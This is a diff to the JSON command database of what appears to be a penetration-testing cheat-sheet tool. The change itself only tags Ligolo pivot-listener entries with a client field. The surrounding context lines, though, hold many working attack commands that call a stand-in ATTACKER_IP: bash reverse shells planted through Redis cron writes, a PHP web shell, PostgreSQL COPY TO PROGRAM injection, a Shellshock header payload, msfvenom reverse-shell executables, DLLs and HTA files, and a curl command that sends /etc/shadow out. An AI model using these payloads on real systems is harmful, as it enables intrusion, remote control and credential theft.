@@ -5950,7 +5950,8 @@
     "explanation": "Only for a target behind Ligolo. In the proxy, select the agent on the target network and run this before the Kali listener. Use that pivot host’s internal IP in the callback command. If you test TCP first, restart the one-shot Kali nc listener afterward.",
     "workflow": true,
     "section": "OPTIONAL · INTERACTIVE SHELL",
-    "route": "1 · Sysadmin"
+    "route": "1 · Sysadmin",
+    "client": "ligolo"
    },
    {
     "cmd": "rlwrap nc -lvnp 4444",
@@ -6883,7 +6884,8 @@
     "explanation": "Only for a target behind Ligolo. In the proxy, select the agent on the target network and run this before the Kali listener. Use that pivot host’s internal IP in the callback command. If you test TCP first, restart the one-shot Kali nc listener afterward.",
     "workflow": true,
     "section": "INTERACTIVE SHELL",
-    "route": "Program execution"
+    "route": "Program execution",
+    "client": "ligolo"
    },
    {
     "cmd": "rlwrap nc -lvnp 4444",
@@ -7278,7 +7280,8 @@
     "section": "CRON",
     "route": [
      "Cron write"
-    ]
+    ],
+    "client": "ligolo"
    },
    {
     "cmd": "redis-cli -h $IP config set dir /var/spool/cron && redis-cli -h $IP config set dbfilename root && redis-cli -h $IP set x '\\n* * * * * bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1\\n' && redis-cli -h $IP save",
@@ -7502,7 +7505,8 @@
     "explanation": "Only for a target behind Ligolo. In the proxy, select the agent on the target network and run this before the Kali listener. Use that pivot host’s internal IP in the callback command. If you test TCP first, restart the one-shot Kali nc listener afterward.",
     "workflow": true,
     "section": "LISTEN",
-    "route": "Manager access"
+    "route": "Manager access",
+    "client": "ligolo"
    },
    {
     "cmd": "curl -s http://$IP:8080/rev/",
@@ -8295,7 +8299,8 @@
    {
     "cmd": "listener_add --addr 0.0.0.0:443 --to 127.0.0.1:443 --tcp",
     "explanation": "Only for a target behind Ligolo. In the proxy, select the agent on the target network and run this before the Kali listener. Use that pivot host’s internal IP in the callback command. If you test TCP first, restart the one-shot Kali nc listener afterward.",
-    "workflow": true
+    "workflow": true,
+    "client": "ligolo"
    },
    {
     "cmd": "cat > revshell.php <<'PHP'\n<?php exec(\"/bin/bash -c 'bash -i >& /dev/tcp/ATTACKER_IP/443 0>&1'\"); ?>\nPHP",
@@ -9767,7 +9772,8 @@
    {
     "cmd": "listener_add --addr 0.0.0.0:443 --to 127.0.0.1:443 --tcp",
     "explanation": "Only for a target behind Ligolo. In the proxy, select the agent on the target network and run this before the Kali listener. Use that pivot host’s internal IP in the callback command. If you test TCP first, restart the one-shot Kali nc listener afterward.",
-    "workflow": true
+    "workflow": true,
+    "client": "ligolo"
    },
    {
     "cmd": "'; COPY (SELECT '') TO PROGRAM 'bash -c \"bash -i >& /dev/tcp/ATTACKER_IP/443 0>&1\"';-- -",
@@ -11389,7 +11395,8 @@
    {
     "cmd": "listener_add --addr 0.0.0.0:443 --to 127.0.0.1:443 --tcp",
     "explanation": "Only for a target behind Ligolo. In the proxy, select the agent on the target network and run this before the Kali listener. Use that pivot host’s internal IP in the callback command. If you test TCP first, restart the one-shot Kali nc listener afterward.",
-    "workflow": true
+    "workflow": true,
+    "client": "ligolo"
    },
    {
     "cmd": "curl -H 'User-Agent: () { :; }; /bin/bash -i >& /dev/tcp/ATTACKER_IP/443 0>&1' http://$IP/cgi-bin/script.sh",
@@ -12889,7 +12896,8 @@
    {
     "cmd": "listener_add --addr 0.0.0.0:443 --to 127.0.0.1:443 --tcp",
     "explanation": "Only for a target behind Ligolo. In the proxy, select the agent on the target network and run this before the Kali listener. Use that pivot host’s internal IP in the callback command. If you test TCP first, restart the one-shot Kali nc listener afterward.",
-    "workflow": true
+    "workflow": true,
+    "client": "ligolo"
    },
    {
     "cmd": "cp /usr/share/powershell-empire/empire/server/data/module_source/management/powercat.ps1 . && python3 -m http.server 8081",
@@ -13241,7 +13249,8 @@
    {
     "cmd": "listener_add --addr 0.0.0.0:443 --to 127.0.0.1:443 --tcp",
     "explanation": "Only for a target behind Ligolo. In the proxy, select the agent on the target network and run this before the Kali listener. Use that pivot host’s internal IP in the callback command. If you test TCP first, restart the one-shot Kali nc listener afterward.",
-    "workflow": true
+    "workflow": true,
+    "client": "ligolo"
    },
    {
     "cmd": "sudo rlwrap nc -lvnp 443",
@@ -14964,7 +14973,8 @@
    {
     "cmd": "listener_add --addr 0.0.0.0:443 --to 127.0.0.1:443 --tcp",
     "explanation": "Only for a target behind Ligolo. In the proxy, select the agent on the target network and run this before the Kali listener. Use that pivot host’s internal IP in the callback command. If you test TCP first, restart the one-shot Kali nc listener afterward.",
-    "workflow": true
+    "workflow": true,
+    "client": "ligolo"
    },
    {
     "cmd": "echo 'bash -i >& /dev/tcp/ATTACKER_IP/443 0>&1' > /path/rev.sh && chmod +x /path/rev.sh",
@@ -16365,7 +16375,8 @@
    {
     "cmd": "listener_add --addr 0.0.0.0:443 --to 127.0.0.1:443 --tcp",
     "explanation": "Only for a target behind Ligolo. In the proxy, select the agent on the target network and run this before the Kali listener. Use that pivot host’s internal IP in the callback command. If you test TCP first, restart the one-shot Kali nc listener afterward.",
-    "workflow": true
+    "workflow": true,
+    "client": "ligolo"
    }
   ],
   "conditional": {
@@ -17600,7 +17611,8 @@
     "route": [
      "evil-winrm",
      "Rev shell (cmd)"
-    ]
+    ],
+    "client": "ligolo"
    },
    {
     "cmd": "sudo rlwrap nc -lvnp 443",
@@ -19562,7 +19574,8 @@
    {
     "cmd": "listener_add --addr 0.0.0.0:443 --to 127.0.0.1:443 --tcp",
     "explanation": "Only for a target behind Ligolo. In the proxy, select the agent on the target network and run this before the Kali listener. Use that pivot host’s internal IP in the callback command. If you test TCP first, restart the one-shot Kali nc listener afterward.",
-    "workflow": true
+    "workflow": true,
+    "client": "ligolo"
    },
    {
     "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f exe -o Vuln.exe",
@@ -20772,7 +20785,8 @@
     "cmd": "listener_add --addr 0.0.0.0:4444 --to 127.0.0.1:4444 --tcp",
     "explanation": "For an internal target behind Ligolo, select the agent on the target network and relay port 4444 from the pivot host to the Kali listener. Use the pivot host’s internal IP in the target-side transfer command.",
     "workflow": true,
-    "section": "DUMP"
+    "section": "DUMP",
+    "client": "ligolo"
    },
    {
     "cmd": "sudo -i",
@@ -26348,12 +26362,14 @@
    {
     "cmd": "listener_add --addr 0.0.0.0:80 --to 127.0.0.1:80 --tcp",
     "explanation": "For an internal target behind Ligolo, select the agent on the target network and relay port 80 from the pivot host to the Kali listener. Use the pivot host’s internal IP in the target-side transfer command.",
-    "workflow": true
+    "workflow": true,
+    "client": "ligolo"
    },
    {
     "cmd": "listener_add --addr 0.0.0.0:9001 --to 127.0.0.1:9001 --tcp",
     "explanation": "For an internal target behind Ligolo, select the agent on the target network and relay port 9001 from the pivot host to the Kali listener. Use the pivot host’s internal IP in the target-side transfer command.",
-    "workflow": true
+    "workflow": true,
+    "client": "ligolo"
    },
    {
     "cmd": "markserve serve --port 80 --upload",
@@ -26615,7 +26631,8 @@
    {
     "cmd": "listener_add --addr 0.0.0.0:9001 --to 127.0.0.1:9001 --tcp",
     "explanation": "For an internal target behind Ligolo, select the agent on the target network and relay port 9001 from the pivot host to the Kali listener. Use the pivot host’s internal IP in the target-side transfer command.",
-    "workflow": true
+    "workflow": true,
+    "client": "ligolo"
    },
    {
     "cmd": "curl -X POST http://ATTACKER_IP/ -d @/etc/shadow",
@@ -26745,7 +26762,8 @@
    {
     "cmd": "listener_add --addr 0.0.0.0:443 --to 127.0.0.1:443 --tcp",
     "explanation": "Only for a target behind Ligolo. In the proxy, select the agent on the target network and run this before the Kali listener. Use that pivot host’s internal IP in the callback command. If you test TCP first, restart the one-shot Kali nc listener afterward.",
-    "workflow": true
+    "workflow": true,
+    "client": "ligolo"
    },
    {
     "cmd": "stty raw -echo; (stty size; cat) | nc -lvnp 4444",
@@ -27205,7 +27223,8 @@
    {
     "cmd": "listener_add --addr 0.0.0.0:443 --to 127.0.0.1:443 --tcp",
     "explanation": "Only for a target behind Ligolo. In the proxy, select the agent on the target network and run this before the Kali listener. Use that pivot host’s internal IP in the callback command. If you test TCP first, restart the one-shot Kali nc listener afterward.",
-    "workflow": true
+    "workflow": true,
+    "client": "ligolo"
    },
    {
     "cmd": "msfvenom -p windows/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f exe -o rev32.exe",
@@ -27475,7 +27494,8 @@
     "cmd": "listener_add --addr 0.0.0.0:443 --to 127.0.0.1:443 --tcp",
     "explanation": "Only for a target behind Ligolo. In the proxy, select the agent on the target network and run this before the Kali listener. Use that pivot host’s internal IP in the callback command. If you test TCP first, restart the one-shot Kali nc listener afterward.",
     "workflow": true,
-    "section": "RUN"
+    "section": "RUN",
+    "client": "ligolo"
    },
    {
     "cmd": "cmd /c \"%TEMP%\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
@@ -27883,7 +27903,8 @@
    {
     "cmd": "autoroute",
     "section": "TUNNEL",
-    "explanation": "In the proxy console: session → 1, then autoroute → pick the internal subnet → Create a new interface → any name, or leave empty for random → Start: Yes. It creates and routes the interface itself"
+    "explanation": "In the proxy console: session → 1, then autoroute → pick the internal subnet → Create a new interface → any name, or leave empty for random → Start: Yes. It creates and routes the interface itself",
+    "client": "ligolo"
    },
    {
     "cmd": "sudo ip tuntap add user $(whoami) mode tun '<iface>' && sudo ip link set '<iface>' up",
@@ -27896,7 +27917,8 @@
     "cmd": "start --tun '<iface>'",
     "section": "TUNNEL",
     "fallback": true,
-    "explanation": "[LIGOLO PROXY] After session → 1, bring the tunnel up on that interface"
+    "explanation": "[LIGOLO PROXY] After session → 1, bring the tunnel up on that interface",
+    "client": "ligolo"
    },
    {
     "cmd": "sudo ip route add '<net>'.0/24 dev '<iface>'",
@@ -27912,12 +27934,14 @@
    {
     "cmd": "listener_add --addr 0.0.0.0:4444 --to 127.0.0.1:4444 --tcp",
     "section": "CALLBACK THROUGH THE PIVOT",
-    "explanation": "In the Ligolo proxy, select the agent on the target network first. This listens on that pivot host and forwards connections to Kali port 4444."
+    "explanation": "In the Ligolo proxy, select the agent on the target network first. This listens on that pivot host and forwards connections to Kali port 4444.",
+    "client": "ligolo"
    },
    {
     "cmd": "listener_list",
     "section": "CALLBACK THROUGH THE PIVOT",
-    "explanation": "In the Ligolo proxy, confirm the listener is attached to the selected agent. Find the pivot host IP on the target network with ipconfig or ip addr on that host."
+    "explanation": "In the Ligolo proxy, confirm the listener is attached to the selected agent. Find the pivot host IP on the target network with ipconfig or ip addr on that host.",
+    "client": "ligolo"
    },
    {
     "cmd": "powershell -NoProfile -Command \"Test-NetConnection PIVOT_INTERNAL_IP -Port 4444 -InformationLevel Quiet\"",
@@ -27940,7 +27964,8 @@
    {
     "cmd": "listener_add --addr 0.0.0.0:8000 --to 127.0.0.1:80 --tcp",
     "section": "VERIFY",
-    "explanation": "File transfers the same way: internal hosts download from http://<PIVOT_INTERNAL_IP>:8000"
+    "explanation": "File transfers the same way: internal hosts download from http://<PIVOT_INTERNAL_IP>:8000",
+    "client": "ligolo"
    }
   ],
   "seeAlso": [
@@ -28464,7 +28489,8 @@
    },
    {
     "cmd": "listener_add --addr 0.0.0.0:11602 --to 127.0.0.1:11601",
-    "explanation": "[LIGOLO PROXY] Add a listener on the first pivot host that forwards back to your proxy — this is what gives the second hop something to connect to"
+    "explanation": "[LIGOLO PROXY] Add a listener on the first pivot host that forwards back to your proxy — this is what gives the second hop something to connect to",
+    "client": "ligolo"
    },
    {
     "cmd": "ligolo-agent -connect PIVOT1_IP:11602 -ignore-cert",
@@ -31930,7 +31956,8 @@
    {
     "cmd": "listener_add --addr 0.0.0.0:443 --to 127.0.0.1:443 --tcp",
     "explanation": "Only for a target behind Ligolo. In the proxy, select the agent on the target network and run this before the Kali listener. Use that pivot host’s internal IP in the callback command. If you test TCP first, restart the one-shot Kali nc listener afterward.",
-    "workflow": true
+    "workflow": true,
+    "client": "ligolo"
    },
    {
     "cmd": "msfconsole -q -x \"use multi/handler; set payload windows/x64/shell_reverse_tcp; set LHOST ATTACKER_IP; set LPORT 443; set ExitOnSession false; run -j\"",
@@ -33236,7 +33263,8 @@
    {
     "cmd": "listener_add --addr 0.0.0.0:443 --to 127.0.0.1:443 --tcp",
     "explanation": "Only for a target behind Ligolo. In the proxy, select the agent on the target network and run this before the Kali listener. Use that pivot host’s internal IP in the callback command. If you test TCP first, restart the one-shot Kali nc listener afterward.",
-    "workflow": true
+    "workflow": true,
+    "client": "ligolo"
    },
    {
     "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f dll -o rev.dll",
@@ -33581,7 +33609,8 @@
   "alternatives": [
    {
     "cmd": "listener_add --addr 0.0.0.0:4444 --to 127.0.0.1:4444",
-    "explanation": "In the proxy: a reverse-shell listener on the pivot that forwards back to Kali"
+    "explanation": "In the proxy: a reverse-shell listener on the pivot that forwards back to Kali",
+    "client": "ligolo"
    },
    {
     "cmd": "sudo ip route add 240.0.0.1/32 dev ligolo",
@@ -33897,7 +33926,8 @@
    {
     "cmd": "listener_add --addr 0.0.0.0:443 --to 127.0.0.1:443 --tcp",
     "explanation": "Only for a target behind Ligolo. In the proxy, select the agent on the target network and run this before the Kali listener. Use that pivot host’s internal IP in the callback command. If you test TCP first, restart the one-shot Kali nc listener afterward.",
-    "workflow": true
+    "workflow": true,
+    "client": "ligolo"
    }
   ]
  },
@@ -33910,7 +33940,8 @@
    {
     "cmd": "listener_add --addr 0.0.0.0:443 --to 127.0.0.1:443 --tcp",
     "explanation": "Only for a target behind Ligolo. In the proxy, select the agent on the target network and run this before the Kali listener. Use that pivot host’s internal IP in the callback command. If you test TCP first, restart the one-shot Kali nc listener afterward.",
-    "workflow": true
+    "workflow": true,
+    "client": "ligolo"
    },
    {
     "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f hta-psh -o evil.hta",
